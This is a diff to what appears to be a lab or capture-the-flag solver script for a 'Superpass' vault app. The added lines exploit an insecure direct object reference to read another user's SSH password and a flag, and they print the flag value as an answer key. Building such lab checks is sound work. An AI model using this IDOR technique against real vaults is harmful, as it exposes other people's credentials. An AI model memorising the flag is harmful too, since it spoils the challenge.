@@ -160,6 +160,31 @@ def main():
     )
     assert login.status_code == 200 and "Welcome to your vault" in login.text, login.text
 
+    # Alternate release-day path: the QA account can read another user's
+    # actual vault secrets by changing the record ID (Superpass IDOR).
+    idor_corum_record = session.get(
+        http_root + "/vault/row/2",
+        headers=superpass_headers,
+        timeout=12,
+    )
+    assert idor_corum_record.status_code == 200 and 'value="Agile SSH"' in idor_corum_record.text
+    idor_corum_match = re.search(
+        r'<input id="password" name="password" type="text" value="([^"]+)"',
+        idor_corum_record.text,
+    )
+    assert idor_corum_match, "Superpass IDOR did not expose the other user's actual SSH password"
+    idor_web_record = session.get(
+        http_root + "/vault/row/3",
+        headers=superpass_headers,
+        timeout=12,
+    )
+    assert idor_web_record.status_code == 200 and 'value="Operations handover"' in idor_web_record.text
+    idor_web_match = re.search(
+        r'<input id="password" name="password" type="text" value="([^"]+)"',
+        idor_web_record.text,
+    )
+    assert idor_web_match and idor_web_match.group(1) == "TTP{q7m2v5k4r3x6p2wy}", "Superpass IDOR did not expose the Web Flag value"
+
     lfi = session.get(
         http_root + "/download",
         headers=superpass_headers,
@@ -184,6 +209,7 @@ def main():
     )
     assert corum_match, "The forged Superpass session did not expose the expected SSH vault entry"
     corum_password = corum_match.group(1)
+    assert corum_password == idor_corum_match.group(1), "The primary file-read/session path and alternate IDOR path disagree on the SSH credential"
     web_flag = WEB_FLAG_RE.search(vault.text)
     assert web_flag and web_flag.group(0) == "TTP{q7m2v5k4r3x6p2wy}", "Superpass vault did not expose the expected Web Flag"
 
